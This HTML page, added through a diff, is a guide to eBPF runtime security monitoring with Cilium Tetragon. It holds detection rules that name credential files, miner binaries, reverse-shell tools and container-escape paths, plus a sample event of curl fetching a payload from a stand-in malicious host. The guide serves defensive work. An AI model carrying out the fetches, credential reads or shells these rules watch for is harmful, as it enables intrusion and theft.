@@ -1,0 +1,333 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Implementing eBPF Security Monitoring | risks.dev</title>
+<meta name="description" content="Implements eBPF-based security monitoring using Cilium Tetragon for real-time process execution tracking, network connection observability, file access...">
+<link rel="canonical" href="https://risks.dev/wiki/guides/implementing-ebpf-security-monitoring">
+<meta property="og:title" content="Implementing eBPF Security Monitoring | risks.dev">
+<meta property="og:description" content="Implements eBPF-based security monitoring using Cilium Tetragon for real-time process execution tracking, network connection observability, file access...">
+<meta property="og:url" content="https://risks.dev/wiki/guides/implementing-ebpf-security-monitoring">
+<meta property="og:type" content="website">
+<meta name="agent:instructions" content="Use this search API to find security guides on this site with keywords, instead of crawling individual pages. Results are returned in Markdown.">
+<meta name="agent:endpoint" content="https://risks.dev/.well-known/search?q={query}">
+<meta name="agent:method" content="GET">
+<meta name="agent:documentation" content="https://developers.cloudflare.com/ai-search/how-to/search-for-agents/">
+<link rel="icon" href="/favicon.svg" type="image/svg+xml">
+<link rel="stylesheet" href="/site.css">
+<script src="/webmcp.js" defer></script>
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+<header class="top wrap">
+  <a class="brand" href="/"><img src="/favicon.svg" alt="" width="28" height="28">risks.dev</a>
+  <nav aria-label="Main"><a href="/#connect">Connect</a><a href="/wiki">Wiki</a><a href="/support">Support</a></nav>
+</header>
+<main id="main">
+<article class="wrap prose wiki">
+<nav class="crumbs" aria-label="Breadcrumb"><a href="/wiki">Wiki</a> <span aria-hidden="true">/</span> <a href="/wiki/guides">Guides</a> <span aria-hidden="true">/</span> <a href="/wiki/subjects/security-operations">Security operations</a></nav>
+<h1>Implementing eBPF Security Monitoring</h1>
+<p class="lead">Implements eBPF-based security monitoring using Cilium Tetragon for real-time process execution tracking, network connection observability, file access auditing, and runtime enforcement. Covers TracingPolicy CRD authoring with kprobe/tracepoint hooks, in-kernel filtering via matchArgs/matchBinaries selectors, JSON event export, and integration with SIEM pipelines. Use when building kernel-level runtime security observability for Linux hosts or Kubernetes clusters.</p>
+<details class="toc"><summary>On this page</summary><ul><li><a href="#s-when-to-use">When to Use</a></li><li><a href="#s-prerequisites">Prerequisites</a></li><li><a href="#s-instructions">Instructions</a></li><li><a href="#s-examples">Examples</a></li></ul></details>
+<blockquote>
+<p><strong>Note from risks.dev:</strong> We changed this guide on December 19, 2026: installs now use fixed versions and check downloads before running them; corrected tool options that don&#39;t exist in current versions.</p>
+</blockquote>
+<h2 id="s-when-to-use">When to Use</h2>
+<ul>
+<li>When deploying kernel-level runtime security monitoring on Linux hosts or Kubernetes clusters</li>
+<li>When you need sub-millisecond visibility into process execution, network connections, and file access</li>
+<li>When traditional userspace monitoring tools introduce unacceptable performance overhead</li>
+<li>When building detection pipelines that require in-kernel filtering before events reach userspace</li>
+<li>When enforcing runtime security policies (kill process, send signal) at the kernel level</li>
+</ul>
+<h2 id="s-prerequisites">Prerequisites</h2>
+<ul>
+<li>Linux kernel 5.3+ with BTF (BPF Type Format) support enabled</li>
+<li>Kubernetes 1.24+ cluster (for Kubernetes deployment) or standalone Linux host</li>
+<li>Helm 3.x installed (for Kubernetes deployment)</li>
+<li><code>kubectl</code> configured with cluster access</li>
+<li><code>tetra</code> CLI installed for local event streaming</li>
+<li>Python 3.8+ with <code>requests</code>, <code>kubernetes</code>, <code>pyyaml</code> dependencies</li>
+<li>Root or CAP_BPF/CAP_SYS_ADMIN capabilities for eBPF program loading</li>
+</ul>
+<h2 id="s-instructions">Instructions</h2>
+<h3 id="s-1-install-tetragon-on-kubernetes">1. Install Tetragon on Kubernetes</h3>
+<p>Deploy Tetragon via Helm to get default process lifecycle observability:</p>
+<pre tabindex="0"><code>helm repo add cilium https://helm.cilium.io
+helm repo update
+helm install tetragon cilium/tetragon --version 1.8.0 -n kube-system \
+  --set tetragon.enableProcessCred=true \
+  --set tetragon.enableProcessNs=true</code></pre>
+<p>Verify the installation:</p>
+<pre tabindex="0"><code>kubectl get pods -n kube-system -l app.kubernetes.io/name=tetragon
+kubectl logs -n kube-system -l app.kubernetes.io/name=tetragon -c export-stdout -f | head -20</code></pre>
+<h3 id="s-2-install-tetragon-on-standalone-linux">2. Install Tetragon on Standalone Linux</h3>
+<p>For non-Kubernetes Linux hosts, install from the tarball release:</p>
+<pre tabindex="0"><code># Download a fixed release, and only unpack it if the SHA-256 matches
+# To use a newer release, change the version and the SHA-256 together, using the maker's release page.
+curl -fsSLO https://github.com/cilium/tetragon/releases/download/v1.8.0/tetragon-v1.8.0-amd64.tar.gz
+echo &quot;e88691c5f05a2a61aba58974a080603050b924c7f13ecc06f3d05172feb05f59  tetragon-v1.8.0-amd64.tar.gz&quot; | sha256sum -c - &amp;&amp; \
+  tar -xzf tetragon-v1.8.0-amd64.tar.gz
+
+# Read the install script, then run it. It sets Tetragon up as a system service
+less tetragon-v1.8.0-amd64/install.sh
+(cd tetragon-v1.8.0-amd64 &amp;&amp; sudo ./install.sh)
+sudo systemctl status tetragon
+
+# Stream events
+tetra getevents -o compact</code></pre>
+<h3 id="s-3-monitor-process-execution-default">3. Monitor Process Execution (Default)</h3>
+<p>Tetragon generates <code>process_exec</code> and <code>process_exit</code> events by default without any TracingPolicy:</p>
+<pre tabindex="0"><code># Stream process events in compact format
+tetra getevents -o compact
+
+# Stream in JSON for SIEM ingestion
+tetra getevents -o json | jq '.process_exec // .process_exit'</code></pre>
+<p>Example <code>process_exec</code> JSON event:</p>
+<pre tabindex="0"><code>{
+  &quot;process_exec&quot;: {
+    &quot;process&quot;: {
+      &quot;binary&quot;: &quot;/usr/bin/curl&quot;,
+      &quot;arguments&quot;: &quot;https://malicious.example.com/payload&quot;,
+      &quot;cwd&quot;: &quot;/tmp&quot;,
+      &quot;uid&quot;: 1000,
+      &quot;pod&quot;: {
+        &quot;namespace&quot;: &quot;default&quot;,
+        &quot;name&quot;: &quot;webapp-7b4d9f8c6-x2k9p&quot;
+      },
+      &quot;parent&quot;: {
+        &quot;binary&quot;: &quot;/bin/bash&quot;,
+        &quot;pid&quot;: 1234
+      }
+    }
+  }
+}</code></pre>
+<h3 id="s-4-author-tracingpolicy-for-file-access-monitoring">4. Author TracingPolicy for File Access Monitoring</h3>
+<p>Create a TracingPolicy CRD to monitor access to sensitive files via the <code>sys_openat</code> kprobe:</p>
+<pre tabindex="0"><code># file-access-monitor.yaml
+apiVersion: cilium.io/v1alpha1
+kind: TracingPolicy
+metadata:
+  name: monitor-sensitive-file-access
+spec:
+  kprobes:
+    - call: &quot;fd_install&quot;
+      syscall: false
+      args:
+        - index: 0
+          type: &quot;int&quot;
+        - index: 1
+          type: &quot;file&quot;
+      selectors:
+        - matchArgs:
+            - index: 1
+              operator: &quot;Prefix&quot;
+              values:
+                - &quot;/etc/shadow&quot;
+                - &quot;/etc/passwd&quot;
+                - &quot;/etc/sudoers&quot;
+                - &quot;/root/.ssh/&quot;
+                - &quot;/etc/kubernetes/pki/&quot;
+          matchActions:
+            - action: Post</code></pre>
+<p>Apply and observe:</p>
+<pre tabindex="0"><code>kubectl apply -f file-access-monitor.yaml
+tetra getevents -o compact --event-types PROCESS_KPROBE</code></pre>
+<h3 id="s-5-author-tracingpolicy-for-network-connection-monitoring">5. Author TracingPolicy for Network Connection Monitoring</h3>
+<p>Monitor outbound TCP connections using the <code>tcp_connect</code> kprobe:</p>
+<pre tabindex="0"><code># network-monitor.yaml
+apiVersion: cilium.io/v1alpha1
+kind: TracingPolicy
+metadata:
+  name: monitor-tcp-connections
+spec:
+  kprobes:
+    - call: &quot;tcp_connect&quot;
+      syscall: false
+      args:
+        - index: 0
+          type: &quot;sock&quot;
+      selectors:
+        - matchActions:
+            - action: Post</code></pre>
+<h3 id="s-6-author-tracingpolicy-for-privilege-escalation-detection">6. Author TracingPolicy for Privilege Escalation Detection</h3>
+<p>Detect setuid/setgid calls that may indicate privilege escalation:</p>
+<pre tabindex="0"><code># privilege-escalation-detect.yaml
+apiVersion: cilium.io/v1alpha1
+kind: TracingPolicy
+metadata:
+  name: detect-privilege-escalation
+spec:
+  kprobes:
+    - call: &quot;__sys_setuid&quot;
+      syscall: false
+      args:
+        - index: 0
+          type: &quot;int&quot;
+      selectors:
+        - matchArgs:
+            - index: 0
+              operator: &quot;Equal&quot;
+              values:
+                - &quot;0&quot;
+          matchActions:
+            - action: Post
+    - call: &quot;commit_creds&quot;
+      syscall: false
+      args:
+        - index: 0
+          type: &quot;cred&quot;
+      selectors:
+        - matchActions:
+            - action: Post</code></pre>
+<h3 id="s-7-runtime-enforcement-with-sigkill-action">7. Runtime Enforcement with Sigkill Action</h3>
+<p>Block unauthorized binary execution by killing the process in-kernel:</p>
+<pre tabindex="0"><code># enforce-binary-allowlist.yaml
+apiVersion: cilium.io/v1alpha1
+kind: TracingPolicy
+metadata:
+  name: enforce-no-crypto-miners
+spec:
+  kprobes:
+    - call: &quot;sys_execve&quot;
+      syscall: true
+      args:
+        - index: 0
+          type: &quot;string&quot;
+      selectors:
+        - matchArgs:
+            - index: 0
+              operator: &quot;Postfix&quot;
+              values:
+                - &quot;xmrig&quot;
+                - &quot;minerd&quot;
+                - &quot;cpuminer&quot;
+                - &quot;cryptonight&quot;
+          matchActions:
+            - action: Sigkill</code></pre>
+<h3 id="s-8-export-events-to-siem">8. Export Events to SIEM</h3>
+<p>Configure Tetragon to export JSON events to a file sink for Fluentd/Filebeat/Vector ingestion:</p>
+<pre tabindex="0"><code># Helm values for file export
+helm upgrade tetragon cilium/tetragon --version 1.8.0 -n kube-system \
+  --set tetragon.exportFilename=/var/log/tetragon/tetragon.log \
+  --set tetragon.exportFileMaxSizeMB=100 \
+  --set tetragon.exportFileMaxBackups=5</code></pre>
+<p>Then configure your log shipper (e.g., Filebeat) to tail <code>/var/log/tetragon/tetragon.log</code> and send to your SIEM.</p>
+<h3 id="s-9-kubernetes-aware-namespace-filtering">9. Kubernetes-Aware Namespace Filtering</h3>
+<p>Use <code>TracingPolicyNamespaced</code> to scope monitoring to specific namespaces:</p>
+<pre tabindex="0"><code>apiVersion: cilium.io/v1alpha1
+kind: TracingPolicyNamespaced
+metadata:
+  name: monitor-production-file-access
+  namespace: production
+spec:
+  kprobes:
+    - call: &quot;fd_install&quot;
+      syscall: false
+      args:
+        - index: 0
+          type: &quot;int&quot;
+        - index: 1
+          type: &quot;file&quot;
+      selectors:
+        - matchArgs:
+            - index: 1
+              operator: &quot;Prefix&quot;
+              values:
+                - &quot;/etc/shadow&quot;
+                - &quot;/etc/passwd&quot;</code></pre>
+<h2 id="s-examples">Examples</h2>
+<h3 id="s-detect-reverse-shell-connections">Detect Reverse Shell Connections</h3>
+<pre tabindex="0"><code># reverse-shell-detect.yaml
+apiVersion: cilium.io/v1alpha1
+kind: TracingPolicy
+metadata:
+  name: detect-reverse-shells
+spec:
+  kprobes:
+    - call: &quot;tcp_connect&quot;
+      syscall: false
+      args:
+        - index: 0
+          type: &quot;sock&quot;
+      selectors:
+        - matchBinaries:
+            - operator: &quot;In&quot;
+              values:
+                - &quot;/bin/bash&quot;
+                - &quot;/bin/sh&quot;
+                - &quot;/usr/bin/python3&quot;
+                - &quot;/usr/bin/perl&quot;
+                - &quot;/usr/bin/nc&quot;
+                - &quot;/usr/bin/ncat&quot;
+          matchActions:
+            - action: Post</code></pre>
+<h3 id="s-monitor-container-escape-attempts">Monitor Container Escape Attempts</h3>
+<pre tabindex="0"><code># container-escape-detect.yaml
+apiVersion: cilium.io/v1alpha1
+kind: TracingPolicy
+metadata:
+  name: detect-container-escape
+spec:
+  kprobes:
+    - call: &quot;sys_openat&quot;
+      syscall: true
+      args:
+        - index: 0
+          type: &quot;int&quot;
+        - index: 1
+          type: &quot;string&quot;
+      selectors:
+        - matchArgs:
+            - index: 1
+              operator: &quot;Prefix&quot;
+              values:
+                - &quot;/proc/1/root&quot;
+                - &quot;/proc/1/ns&quot;
+                - &quot;/sys/kernel/security&quot;
+                - &quot;/proc/sysrq-trigger&quot;
+          matchActions:
+            - action: Post
+    - call: &quot;sys_mount&quot;
+      syscall: true
+      args:
+        - index: 0
+          type: &quot;string&quot;
+        - index: 1
+          type: &quot;string&quot;
+        - index: 2
+          type: &quot;string&quot;
+      selectors:
+        - matchActions:
+            - action: Post</code></pre>
+<h3 id="s-full-event-pipeline-tetragon-to-elasticsearch">Full Event Pipeline: Tetragon to Elasticsearch</h3>
+<pre tabindex="0"><code># Use tetra CLI to pipe events through jq into Elasticsearch
+tetra getevents -o json | jq -c 'select(.process_kprobe != null)' | \
+  while IFS= read -r line; do
+    curl -s -X POST &quot;http://elasticsearch:9200/tetragon-events/_doc&quot; \
+      -H &quot;Content-Type: application/json&quot; \
+      -d &quot;$line&quot;
+  done</code></pre>
+
+<h2 id="about-this-guide">About this guide</h2>
+<ul>
+<li>Subject: <a href="/wiki/subjects/security-operations">Security operations</a></li>
+<li>Name to use with <a href="/wiki/mcp-tools#get_skill">get_skill</a>: <code>implementing-ebpf-security-monitoring</code></li>
+<li>MITRE ATT&amp;CK: T1078, T1190, T1059, T1685.002, T1685.005</li>
+<li>NIST CSF: DE.CM-01, RS.MA-01, GV.OV-01, DE.AE-02</li>
+<li><a href="/skills/implementing-ebpf-security-monitoring/SKILL.md">Markdown file</a></li>
+</ul>
+<p>From <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, <a href="/LICENSE.txt">Apache 2.0</a>. It can be wrong or out of date, so review commands before running them.</p>
+<h2 id="related-guides">Related guides</h2>
+<ul><li><a href="/wiki/guides/implementing-runtime-security-with-tetragon">Implementing Runtime Security with Tetragon</a></li><li><a href="/wiki/guides/detecting-container-runtime-threats-with-falco">Detecting Container Runtime Threats with Falco</a></li><li><a href="/wiki/guides/implementing-log-forwarding-with-fluentd">Implementing Log Forwarding with Fluentd</a></li><li><a href="/wiki/guides/analyzing-kubernetes-audit-logs">Analyzing Kubernetes Audit Logs</a></li><li><a href="/wiki/guides/performing-cloud-native-forensics-with-falco">Performing Cloud Native Forensics with Falco</a></li></ul>
+</article>
+</main>
+<footer>
+  <div class="wrap">
+    <p>Skill guides: <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, used under the <a href="/LICENSE.txt">Apache 2.0 license</a>. risks.dev is an independent project and isn't affiliated with Anthropic.</p>
+    <nav aria-label="Footer"><a href="/support">Support</a><a href="/privacy">Privacy</a><a href="/llms.txt">llms.txt</a></nav>
+  </div>
+</footer>
+</body>
+</html>
